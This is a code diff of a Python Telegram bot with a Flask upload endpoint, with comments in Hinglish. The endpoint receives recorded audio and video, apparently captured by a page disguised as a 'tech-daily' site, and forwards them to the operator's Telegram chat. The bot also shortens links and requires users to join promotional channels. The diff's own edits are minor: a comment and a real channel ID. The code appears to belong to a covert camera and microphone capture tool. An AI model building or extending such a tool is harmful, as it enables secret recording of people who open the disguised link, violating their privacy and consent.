@@ -26,6 +26,7 @@ def upload_file():
             bot.send_voice(chat_id, request.files['audio'].read(), caption="🎙️ **Audio Recorded**")
         elif 'video' in request.files:
             vid = request.files['video']
+            # Video ko document ki tarah bhejenge taaki 0 second na ho
             bot.send_document(chat_id, vid.read(), visible_file_name="capture.webm", caption="🎥 **Video Recorded**")
         
         return jsonify({"status": "success"}), 200
@@ -41,10 +42,10 @@ threading.Thread(target=run_flask, daemon=True).start()
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "YOUR_BOT_TOKEN_HERE") 
 WEBSITE_URL = "https://uuntoldvishal.github.io/tech-daily"
 
-# Yahan VIP Channel ki Chat ID dalni hai (Niche bataya hai kaise nikalna hai)
+# Tumhari VIP Channel ID yahan add kar di gayi hai
 CHANNELS = [
     {"name": "Elite Vishal", "url": "https://t.me/elitevishal", "chat_id": "@elitevishal"},
-    {"name": "Elite VIP", "url": "https://t.me/+3ACxRd5KaGlhYmM1", "chat_id": -100123456789}, # <-- Yahan apni VIP ID dalo
+    {"name": "Elite VIP", "url": "https://t.me/+3ACxRd5KaGlhYmM1", "chat_id": -1003835376484},
     {"name": "Elite Bro", "url": "https://t.me/elitebroooo", "chat_id": "@elitebroooo"}
 ]
 
@@ -63,14 +64,12 @@ def shorten_url(long_url):
     return long_url
 
 def check_user_joined(user_id):
-    # Yeh function strict check karega
     for ch in CHANNELS:
         try:
             member = bot.get_chat_member(ch["chat_id"], user_id)
             if member.status not in ['member', 'administrator', 'creator']:
                 return False
         except Exception as e:
-            # Agar bot admin nahi hai, toh woh check nahi kar payega, isliye error aayega
             print(f"Error checking {ch['name']}: {e}")
             pass 
     return True
